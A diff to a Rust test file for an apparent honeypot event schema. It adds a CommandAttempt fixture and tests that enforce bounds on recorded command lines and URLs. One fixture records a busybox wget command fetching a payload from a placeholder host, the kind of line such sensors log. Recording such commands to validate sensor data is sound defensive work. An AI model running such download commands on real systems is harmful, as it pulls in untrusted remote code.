@@ -293,6 +293,14 @@ fn built_events() -> Vec<Event> {
             success: false,
         }));
     }
+    bodies.push(EventBody::CommandAttempt(chimera_event::CommandAttempt {
+        command: std::num::NonZeroU32::MIN,
+        context: chimera_event::CommandContext::TelnetLogin,
+        line: "/bin/busybox wget http://192.0.2.44/x".into(),
+        truncated: false,
+        urls: Some(vec!["http://192.0.2.44/x".into()]),
+        urls_truncated: false,
+    }));
     bodies
         .into_iter()
         .enumerate()
@@ -921,4 +929,106 @@ fn decoy_events_never_use_the_sensor_wide_envelope() {
     v["src"] = json!({"ip": "203.0.113.7", "port": 51234});
     v["dst"] = json!({"ip": "198.51.100.2", "port": 2323});
     assert!(matches!(rejected(&validator, &v), ParseError::Envelope(_)));
+}
+
+/// #103, agreed as field rev 1: the strict bounds hold in the JSON Schema and in `Event::from_json` alike.
+#[test]
+fn command_attempt_rev_1_bounds_are_enforced_everywhere() {
+    use chimera_event::{COMMAND_ATTEMPT_FIELD_REV, MAX_COMMAND_LINE_BYTES};
+    assert_eq!(COMMAND_ATTEMPT_FIELD_REV, 1);
+    let validator = Validator::new();
+    let base = example("command.attempt");
+    accepted(&validator, &base);
+
+    let with = |pointer: &str, value: Value| {
+        let mut v = base.clone();
+        *v.pointer_mut(pointer).unwrap() = value;
+        v
+    };
+    let with_data = |key: &str, value: Value| {
+        let mut v = base.clone();
+        v["data"][key] = value;
+        v
+    };
+    let without = |key: &str| {
+        let mut v = base.clone();
+        v["data"].as_object_mut().unwrap().remove(key);
+        v
+    };
+
+    for ok in [
+        with("/data/command", json!(4_294_967_295u64)),
+        with_data("truncated", json!(true)),
+        with_data("urls_truncated", json!(true)),
+        without("urls"),
+        with("/data/line", json!("x".repeat(MAX_COMMAND_LINE_BYTES))),
+        with("/data/line", json!("echo \u{1b}[2J")),
+        with(
+            "/data/urls",
+            json!(
+                (0..8)
+                    .map(|i| format!("tftp://192.0.2.{i}:69/a"))
+                    .collect::<Vec<_>>()
+            ),
+        ),
+        with(
+            "/data/urls",
+            json!([format!("https://{}", "a".repeat(248))]),
+        ),
+    ] {
+        accepted(&validator, &ok);
+    }
+
+    // Rejected by both the schema and the reader.
+    for bad in [
+        with("/data/command", json!(0)),
+        with("/data/command", json!(4_294_967_296u64)),
+        with("/data/command", json!(1.5)),
+        with("/data/context", json!("ssh_exec")),
+        with("/data/context", json!("TELNET_LOGIN")),
+        with("/data/line", json!("x".repeat(MAX_COMMAND_LINE_BYTES + 1))),
+        with("/data/line", json!({"text": "enable"})),
+        with_data("truncated", json!("yes")),
+        with("/data/urls", json!([])),
+        with(
+            "/data/urls",
+            json!(
+                (0..9)
+                    .map(|i| format!("http://192.0.2.{i}/a"))
+                    .collect::<Vec<_>>()
+            ),
+        ),
+        with(
+            "/data/urls",
+            json!([format!("https://{}", "a".repeat(249))]),
+        ),
+        with("/data/urls", json!(["http://u:p@192.0.2.1/a"])),
+        with("/data/urls", json!(["http://192.0.2.1/a?k=v"])),
+        with("/data/urls", json!(["http://192.0.2.1/a#f"])),
+        with("/data/urls", json!(["gopher://192.0.2.1/a"])),
+        with("/data/urls", json!(["HTTP://192.0.2.1/a"])),
+        with("/data/urls", json!(["/relative/path"])),
+        with("/data/urls", json!(["http:///no-host"])),
+    ] {
+        rejected(&validator, &bad);
+    }
+
+    // `false` flags are never written, though the schema refuses them and the reader tolerates them.
+    for key in ["truncated", "urls_truncated"] {
+        assert!(
+            validator.check(&with_data(key, json!(false))).is_err(),
+            "{key}"
+        );
+    }
+
+    // A line of 1024 bytes of multi-byte UTF-8 is over the byte bound even though it is under 1024 characters: the
+    // reader measures bytes on the unescaped string.
+    let multi = with(
+        "/data/line",
+        json!("é".repeat(MAX_COMMAND_LINE_BYTES / 2 + 1)),
+    );
+    assert!(matches!(
+        Event::from_json(&multi.to_string()),
+        Err(ParseError::Envelope(EnvelopeError::InvalidCommand(_)))
+    ));
 }
